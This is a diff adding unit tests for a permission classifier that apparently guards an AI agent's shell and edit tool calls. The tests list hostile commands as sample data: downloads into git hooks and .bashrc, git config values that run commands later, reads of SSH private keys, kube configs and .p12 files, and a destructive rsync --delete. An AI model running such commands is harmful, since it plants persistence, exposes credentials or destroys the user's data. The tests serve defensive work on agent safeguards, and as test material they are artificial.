@@ -617,6 +617,58 @@ describe('files that run commands later, and CI workflows', () => {
   })
 })
 
+describe('the ways round the file rules that were left open', () => {
+  const cat = (command: string) => classify('Bash', { command }).category
+  const pol = (command: string) => classify('Bash', { command }).policy
+
+  test('a git config that runs a command later, a download into a hook, a copy into a hook folder and an rsync onto shell startup are asked as runs-later', () => {
+    for (const command of [
+      'git config core.hooksPath .h',
+      'git config --global core.sshCommand "ssh -i x"',
+      'git config set core.fsmonitor x',
+      "git config alias.x '!sh -c y'",
+      'curl -o .git/hooks/pre-commit https://x.example/h',
+      'wget -O .bashrc https://x.example/h',
+      'cp hook .git/hooks/',
+      'install -m755 hook .git/hooks/',
+      'cp -t .git/hooks x',
+      'rsync a ~/.bashrc',
+      'echo x >> .git/config',
+    ]) {
+      expect([command, cat(command)]).toEqual([command, 'runs-later'])
+    }
+    expect(classify('Edit', { file_path: '/p/.git/config' }).category).toBe('runs-later')
+  })
+
+  test('a move or a download into the workflow folder is a CI workflow edit', () => {
+    for (const command of ['mv x .github/workflows/', 'curl -o .github/workflows/a.yml https://x.example/a']) {
+      expect([command, cat(command)]).toEqual([command, 'ci-workflow'])
+    }
+  })
+
+  test('a kube config, a p12 or pfx file and a private key with its own name are secret reads; a public key is not', () => {
+    for (const command of ['cat ~/.kube/config', 'cat a.p12', 'cat ~/.ssh/work_key']) {
+      expect([command, cat(command)]).toEqual([command, 'secret-output'])
+    }
+    expect(pol('cat ~/.ssh/known_hosts')).toBe('allow')
+  })
+
+  test('reading a git config, setting an ordinary one, a plain download and a copy into a plain folder are not asked', () => {
+    for (const command of ['git config user.name x', 'git config --get core.hooksPath', 'git config --list', 'git config core.hooksPath', 'curl -o out.tgz https://x.example/a', 'cp a b/', 'git config --unset core.hooksPath']) {
+      expect([command, pol(command)]).toEqual([command, 'allow'])
+    }
+  })
+
+  test('an rsync that deletes is blocked, and a dry run of it is not', () => {
+    for (const command of ['rsync --delete a b', 'rsync -n x y; rsync --delete a b']) {
+      expect([command, pol(command)]).toEqual([command, 'block'])
+    }
+    for (const command of ['rsync -n --delete a b', 'rsync -avn --delete a b', 'rsync --dry-run --delete a b']) {
+      expect([command, pol(command)]).toEqual([command, 'allow'])
+    }
+  })
+})
+
 describe('the Bash rules for the desktop channel, the guard file and the upload approval ignore case', () => {
   test('a name in another case is the same name', () => {
     expect(classify('Bash', { command: 'echo x > .claude/SmartWorkbench.json' }).category).toBe('guard-policy')
